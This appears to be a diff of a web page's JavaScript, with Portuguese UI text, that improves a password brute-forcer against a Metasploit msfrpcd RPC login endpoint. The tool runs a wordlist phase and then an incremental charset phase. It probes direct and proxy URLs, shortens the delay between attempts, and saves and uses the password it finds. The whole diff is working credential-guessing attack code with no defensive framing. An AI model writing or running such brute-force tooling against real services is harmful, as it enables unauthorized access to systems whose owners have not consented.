@@ -2302,14 +2302,18 @@ button:hover,.btn:hover,.action-btn:hover{
           var mode=(document.getElementById('msf-brute-mode')||{value:'both'}).value||'both';
           var custom=(document.getElementById('msf-brute-custom')||{value:''}).value.trim();
           var spd=parseInt(document.getElementById('msf-brute-speed').value)||2;
-          var delay={1:1200,2:600,3:200,4:50}[spd]||600;
+          var delay={1:800,2:400,3:150,4:30}[spd]||400;
           var o=document.getElementById('msf-out');
           var bs=document.getElementById('msf-brute-status');
           var directUrl='http://'+host+':'+port;
           var proxyUrl='http://'+host+':'+(port+1);
+          var _activeUrl=null; // which URL actually responds
+          var _netErrStreak=0;
 
           document.getElementById('msf-brute-go').style.display='none';
           document.getElementById('msf-brute-stop').style.display='';
+
+          function log(html){if(o){o.innerHTML+=html;o.scrollTop=99999;}}
 
           function onFound(pass,url){
             _msfBruteRunning=false;
@@ -2317,10 +2321,11 @@ button:hover,.btn:hover,.action-btn:hover{
             document.getElementById('msf-brute-stop').style.display='none';
             document.getElementById('msf-rpc-pass').value=pass;
             localStorage.setItem('msfPass',pass);
-            if(bs)bs.textContent='\u2713 SENHA: '+pass;
-            if(o)o.innerHTML+='<span style="color:#50fa7b;font-weight:bold">[+] SENHA ENCONTRADA: '+pass+'\n</span>';
+            if(bs)bs.textContent='\u2713 '+pass;
+            log('<span style="color:#50fa7b;font-weight:bold">[+] \u2713 SENHA ENCONTRADA: "'+pass+'"\n</span>');
             _MSF_RPC.connect(url,user,pass,function(){});
-            var s=document.getElementById('msf-rpc-status');if(s){s.textContent='REAL KALI';s.style.color='#50fa7b';s.style.borderColor='#50fa7b';}
+            var s=document.getElementById('msf-rpc-status');
+            if(s){s.textContent='REAL KALI';s.style.color='#50fa7b';s.style.borderColor='#50fa7b';}
           }
 
           function onExhausted(){
@@ -2328,88 +2333,138 @@ button:hover,.btn:hover,.action-btn:hover{
             document.getElementById('msf-brute-go').style.display='';
             document.getElementById('msf-brute-stop').style.display='none';
             if(bs)bs.textContent='Sem sucesso';
-            if(o)o.innerHTML+='<span style="color:#ff5555">[-] Brute force encerrado — senha não encontrada\n</span>';
+            log('<span style="color:#ff5555">[-] Brute force encerrado — senha não encontrada\n</span>');
           }
 
-          function tryUrl(url,pass,onOk,onFail){
+          function onNetworkDown(){
+            _msfBruteRunning=false;
+            document.getElementById('msf-brute-go').style.display='';
+            document.getElementById('msf-brute-stop').style.display='none';
+            if(bs){bs.textContent='Sem conexão';bs.style.color='#ff5555';}
+            log('<span style="color:#ff5555">[-] Servidor inacessível — verifique host/porta e se msfrpcd está rodando\n</span>');
+            log('<span style="color:#ffb86c">[!] Dica: msfrpcd -P <senha> -S -f\n</span>');
+          }
+
+          // rpc call returning 'found'|'wrong'|'neterr'
+          function rpcAuth(url,pass,cb){
             var ctrl=typeof AbortController!=='undefined'?new AbortController():null;
-            var timer=ctrl?setTimeout(function(){ctrl.abort();onFail();},1800):null;
+            var timer=ctrl?setTimeout(function(){ctrl.abort();cb('neterr');},2500):null;
             fetch(url+'/api/1.0',{method:'POST',headers:{'Content-Type':'application/json'},
               body:JSON.stringify(['auth.login',user,pass]),
               signal:ctrl?ctrl.signal:undefined})
               .then(function(r){clearTimeout(timer);return r.json();})
-              .then(function(d){if(d&&d.token){onOk();}else{onFail();}})
-              .catch(function(){clearTimeout(timer);onFail();});
+              .then(function(d){
+                if(d&&d.token){cb('found');}
+                else if(d&&d.error){cb('wrong');} // server replied: auth error
+                else{cb('wrong');}
+              })
+              .catch(function(e){clearTimeout(timer);if(!ctrl||!ctrl.signal||!ctrl.signal.aborted)cb('neterr');});
           }
 
-          function tryCandidate(pass,onNext){
+          // try active URL first (after preflight sets it), fallback if it fails
+          function tryCandidate(pass,onWrong,onNetErr){
             if(!_msfBruteRunning)return;
-            tryUrl(directUrl,pass,
-              function(){onFound(pass,directUrl);},
-              function(){
-                if(!_msfBruteRunning)return;
-                tryUrl(proxyUrl,pass,
-                  function(){onFound(pass,proxyUrl);},
-                  function(){if(_msfBruteRunning)_msfBruteInterval=setTimeout(onNext,delay);}
-                );
+            var url=_activeUrl||directUrl;
+            rpcAuth(url,pass,function(res){
+              if(!_msfBruteRunning)return;
+              if(res==='found'){onFound(pass,url);}
+              else if(res==='wrong'){_netErrStreak=0;onWrong();}
+              else{
+                // neterr on active url — try the other one
+                var fallback=(url===directUrl)?proxyUrl:directUrl;
+                rpcAuth(fallback,pass,function(res2){
+                  if(!_msfBruteRunning)return;
+                  if(res2==='found'){_activeUrl=fallback;onFound(pass,fallback);}
+                  else if(res2==='wrong'){_activeUrl=fallback;_netErrStreak=0;onWrong();}
+                  else{
+                    _netErrStreak++;
+                    if(_netErrStreak>=5){onNetworkDown();}
+                    else{onNetErr();}
+                  }
+                });
               }
-            );
+            });
+          }
+
+          // preflight: determine which url responds before starting loop
+          function preflight(cb){
+            log('<span style="color:#6272a4">[~] Testando conexão com '+directUrl+'...\n</span>');
+            rpcAuth(directUrl,'__preflight__',function(r){
+              if(r==='neterr'){
+                log('<span style="color:#6272a4">[~] Direto inacessível, tentando proxy '+proxyUrl+'...\n</span>');
+                rpcAuth(proxyUrl,'__preflight__',function(r2){
+                  if(r2==='neterr'){cb(false,null);}
+                  else{_activeUrl=proxyUrl;log('<span style="color:#50fa7b">[+] Servidor responde em '+proxyUrl+'\n</span>');cb(true,proxyUrl);}
+                });
+              } else {
+                _activeUrl=directUrl;
+                log('<span style="color:#50fa7b">[+] Servidor responde em '+directUrl+'\n</span>');
+                cb(true,directUrl);
+              }
+            });
           }
 
           // Phase 1: wordlist
           function runWordlist(list,onDone){
             var i=0;
-            if(o)o.innerHTML+='<span style="color:#ffb86c">[*] Fase 1 — Dicionário: '+list.length+' senhas\n</span>';
+            log('<span style="color:#ffb86c">[*] Fase 1 — Dicionário: '+list.length+' senhas\n</span>');
             function step(){
               if(!_msfBruteRunning)return;
               if(i>=list.length){onDone();return;}
               var pass=list[i++];
               if(bs)bs.textContent='[D '+i+'/'+list.length+'] '+pass;
-              tryCandidate(pass,step);
+              tryCandidate(pass,
+                function(){_msfBruteInterval=setTimeout(step,delay);},
+                function(){_msfBruteInterval=setTimeout(step,delay*3);}
+              );
             }
             step();
           }
 
-          // Phase 2: incremental brute force
+          // Phase 2: incremental
           function runIncremental(){
             var charset=(document.getElementById('msf-brute-charset')||{value:'abcdefghijklmnopqrstuvwxyz0123456789'}).value;
             var minL=parseInt((document.getElementById('msf-brute-min-len')||{value:'1'}).value)||1;
             var maxL=parseInt((document.getElementById('msf-brute-max-len')||{value:'5'}).value)||5;
             var iter=makeBruteIter(charset,minL,maxL);
             var total=iter.total();
-            if(o)o.innerHTML+='<span style="color:#ffb86c">[*] Fase 2 — Incremental: '+total.toLocaleString()+' combinações ('+charset.length+' chars, '+minL+'–'+maxL+')\n</span>';
+            log('<span style="color:#ffb86c">[*] Fase 2 — Incremental: '+total.toLocaleString()+' combinações (charset: '+charset.length+', len '+minL+'–'+maxL+')\n</span>');
+            var lastLog=0;
             function step(){
               if(!_msfBruteRunning)return;
               if(iter.done()){onExhausted();return;}
               var pass=iter.next();
               var tried=iter.tried();
-              if(tried%50===0||tried<5){
-                var pct=Math.round(tried/total*100);
-                if(bs)bs.textContent='[I '+tried+'/'+total.toLocaleString()+' '+pct+'%] '+pass;
-                if(o&&tried%200===0)o.innerHTML+='<span style="color:#6272a4">[~] Incremental: '+tried.toLocaleString()+'/'+total.toLocaleString()+' — última: '+pass+'\n</span>',o.scrollTop=99999;
-              }
-              tryCandidate(pass,step);
+              var pct=Math.round(tried/total*100);
+              if(bs&&(tried%20===0||tried<10))bs.textContent='[I '+tried.toLocaleString()+' '+pct+'%] '+pass;
+              if(tried-lastLog>=500){lastLog=tried;log('<span style="color:#6272a4">[~] '+tried.toLocaleString()+'/'+total.toLocaleString()+' ('+pct+'%) — testando: '+pass+'\n</span>');}
+              tryCandidate(pass,
+                function(){_msfBruteInterval=setTimeout(step,delay);},
+                function(){_msfBruteInterval=setTimeout(step,delay*3);}
+              );
             }
             step();
           }
 
-          // orchestrate phases
-          if(mode==='wordlist'){
-            var list=custom?custom.split(',').map(function(s){return s.trim();}).filter(Boolean):MSF_BRUTE_LIST;
-            runWordlist(list,onExhausted);
-          } else if(mode==='incremental'){
-            runIncremental();
-          } else {
-            // both: wordlist first, then incremental
-            var extra=custom?custom.split(',').map(function(s){return s.trim();}).filter(Boolean):[];
-            var list=extra.length?extra.concat(MSF_BRUTE_LIST):MSF_BRUTE_LIST;
-            runWordlist(list,function(){
-              if(_msfBruteRunning){
-                if(o)o.innerHTML+='<span style="color:#ffb86c">[*] Dicionário esgotado — iniciando força bruta incremental...\n</span>';
-                runIncremental();
-              }
-            });
-          }
+          // run with preflight
+          preflight(function(ok){
+            if(!ok){onNetworkDown();return;}
+            if(mode==='wordlist'){
+              var list=custom?custom.split(',').map(function(s){return s.trim();}).filter(Boolean):MSF_BRUTE_LIST;
+              runWordlist(list,onExhausted);
+            } else if(mode==='incremental'){
+              runIncremental();
+            } else {
+              var extra=custom?custom.split(',').map(function(s){return s.trim();}).filter(Boolean):[];
+              var list=extra.length?extra.concat(MSF_BRUTE_LIST):MSF_BRUTE_LIST;
+              runWordlist(list,function(){
+                if(_msfBruteRunning){
+                  log('<span style="color:#ffb86c">[*] Dicionário esgotado — iniciando força bruta incremental...\n</span>');
+                  runIncremental();
+                }
+              });
+            }
+          });
         };
 
         window.msfBruteStop=function(){
